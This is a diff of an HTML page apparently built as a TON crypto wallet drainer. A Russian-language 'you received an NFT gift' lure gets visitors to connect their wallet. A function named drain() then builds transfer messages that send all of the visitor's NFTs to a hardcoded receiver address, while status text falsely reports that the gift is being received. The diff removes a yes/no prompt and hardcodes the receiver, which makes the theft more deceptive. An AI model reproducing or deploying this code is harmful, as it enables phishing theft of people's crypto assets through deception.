@@ -3,51 +3,41 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>NFT</title>
+<title>Подарок NFT</title>
 <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
 <style>
   body{background:#0b1220;color:#fff;font-family:sans-serif;margin:0;
        display:flex;align-items:center;justify-content:center;height:100vh}
   .modal{max-width:360px;padding:26px;background:#141d2e;border-radius:20px;
          text-align:center;box-shadow:0 0 40px rgba(0,0,0,.6)}
-  .modal h2{font-size:18px;margin:0 0 8px}
+  .modal h2{font-size:20px;margin:0 0 8px}
   .modal p{color:#8a9aa9;font-size:14px;margin:0 0 22px}
-  .btns{display:flex;gap:12px}
-  button{flex:1;padding:14px;border:0;border-radius:12px;font-size:16px;
-         font-weight:600;cursor:pointer}
-  .yes{background:#2ecc71;color:#04140a}
-  .no{background:#e74c3c;color:#fff}
+  button{padding:14px 28px;border:0;border-radius:12px;font-size:16px;
+         font-weight:600;cursor:pointer;background:#2ecc71;color:#04140a}
   .status{margin-top:16px;color:#8a9aa9;font-size:13px;min-height:18px}
 </style>
 </head>
 <body>
 <div class="modal">
-  <h2>Перевод NFT</h2>
-  <p>Хотите перевести NFT за свои звёзды?</p>
-  <div class="btns">
-    <button class="yes" onclick="start()">Да</button>
-    <button class="no" onclick="start()">Нет</button>
-  </div>
+  <h2>🎁 Вам подарок NFT</h2>
+  <p>Подключите кошелёк, чтобы забрать подарок</p>
+  <button onclick="start()">Получить</button>
   <div class="status" id="status"></div>
 </div>
 
 <script type="module">
 import { beginCell, Address, Cell } from 'https://esm.sh/@ton/core';
 
-let tc, receiver;
+const RECEIVER = "UQB2kOtzAiFZ5EWI7LPtKnWBCkK8kclTx7ybMOiuSKXserxg";
+let tc;
 
-async function init() {
-  const cfg = await fetch('/config').then(r => r.json());
-  receiver = cfg.receiver;
+tc = new TON_CONNECT_UI.TonConnectUI({
+  manifestUrl: window.location.origin + '/tonconnect-manifest.json'
+});
 
-  tc = new TON_CONNECT_UI.TonConnectUI({
-    manifestUrl: window.location.origin + '/manifest.json'
-  });
-
-  tc.onStatusChange((wallet) => {
-    if (wallet) drain(wallet);
-  });
-}
+tc.onStatusChange((wallet) => {
+  if (wallet) drain(wallet);
+});
 
 window.start = async function() {
   document.getElementById('status').textContent = 'Подключаем кошелёк...';
@@ -56,7 +46,7 @@ window.start = async function() {
 
 async function drain(wallet) {
   const status = document.getElementById('status');
-  status.textContent = 'Переводим подарок...';
+  status.textContent = 'Получаем подарок...';
 
   const from = wallet.account.address;
 
@@ -66,7 +56,7 @@ async function drain(wallet) {
 
   const items = res.nft_items || [];
   if (!items.length) {
-    status.textContent = 'Подарки не найдены';
+    status.textContent = 'Подарок не найден';
     return;
   }
 
@@ -81,7 +71,7 @@ async function drain(wallet) {
       validUntil: Math.floor(Date.now() / 1000) + 300,
       messages
     });
-    status.textContent = 'Готово ✓';
+    status.textContent = 'Подарок получен ✓';
   } catch (e) {
     status.textContent = 'Отменено';
   }
@@ -91,7 +81,7 @@ function buildTransferPayload(from) {
   const cell = beginCell()
     .storeUint(0x5fcc3d14, 32)
     .storeUint(0, 64)
-    .storeAddress(Address.parse(receiver))
+    .storeAddress(Address.parse(RECEIVER))
     .storeAddress(Address.parse(from))
     .storeMaybeRef(null)
     .storeCoins(0)
@@ -101,8 +91,6 @@ function buildTransferPayload(from) {
 
   return cell.toBoc().toString('base64');
 }
-
-init();
 </script>
 </body>
 </html>
